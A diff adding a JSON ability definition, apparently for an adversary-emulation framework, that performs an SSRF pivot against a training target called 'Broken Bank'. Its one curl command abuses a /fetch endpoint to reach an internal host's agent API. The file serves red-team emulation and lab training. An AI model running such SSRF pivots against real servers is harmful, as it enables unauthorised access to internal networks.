@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "2b6e521c-26f4-4405-9280-7a138ca21104",
+    "tactic":  "lateral-movement",
+    "technique_name":  "Lateral Tool Transfer",
+    "technique_id":  "T1570",
+    "name":  "BB-SSRFPivot",
+    "description":  "Use /fetch SSRF to pivot and reach other internal hosts from Broken Bank server [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s \u0027http://localhost:8888/fetch?url=http://10.2.0.47:8888/api/v2/agents\u0027 2\u003e/dev/null",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "lateral-movement"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
